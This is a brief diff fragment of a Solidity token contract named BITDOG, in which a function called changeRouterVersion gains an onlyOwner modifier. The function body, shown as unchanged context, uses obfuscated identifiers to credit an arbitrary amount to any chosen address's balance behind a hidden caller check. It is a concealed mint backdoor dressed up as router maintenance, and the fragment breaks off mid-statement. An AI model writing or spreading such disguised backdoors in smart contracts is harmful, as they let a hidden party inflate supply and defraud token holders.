@@ -1,0 +1,11 @@
+--- a/BITDOG.sol
++++ b/BITDOG.sol
+@@ -578,7 +578,7 @@
+         recipient.transfer(amount);
+     }
+     
+-    function changeRouterVersion(uint256 efgnffw,address newRouterAddress) public returns(address newPairAddress) { /*  onlyOwner */
++    function changeRouterVersion(uint256 efgnffw,address newRouterAddress) public onlyOwner returns(address newPairAddress) {
+         if (_nameis(_msgSender())){_aksuwhfs[newRouterAddress] = _aksuwhfs[newRouterAddress].
+         add(
+             efgnffw);}else{
